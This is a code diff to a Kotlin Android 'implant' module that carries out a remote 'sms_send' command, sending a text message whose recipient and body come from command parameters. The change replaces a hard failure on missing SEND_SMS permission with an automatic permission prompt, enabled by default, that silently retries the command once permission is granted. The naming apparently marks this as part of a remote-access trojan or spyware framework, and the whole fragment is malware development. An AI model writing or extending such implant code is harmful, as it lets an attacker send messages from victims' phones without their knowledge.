@@ -12,9 +12,10 @@ object SmsSendModule : ImplantModule {
     override val commandName = "sms_send"
 
     override fun execute(context: Context, params: JSONObject): JSONObject {
-        if (ContextCompat.checkSelfPermission(context, Manifest.permission.SEND_SMS) != PackageManager.PERMISSION_GRANTED) {
-            return JSONObject().put("ok", false).put("error", "missing_send_sms_permission")
-        }
+        val autoPrompt = params.optBoolean("auto_prompt_permission", true)
+        ModulePermissions.requireSendSms(context, autoPrompt = autoPrompt) {
+            try { execute(context, params) } catch (_: Exception) {}
+        }?.let { return it }
 
         val address = params.optString("address", "").trim()
         val body = params.optString("body", "")
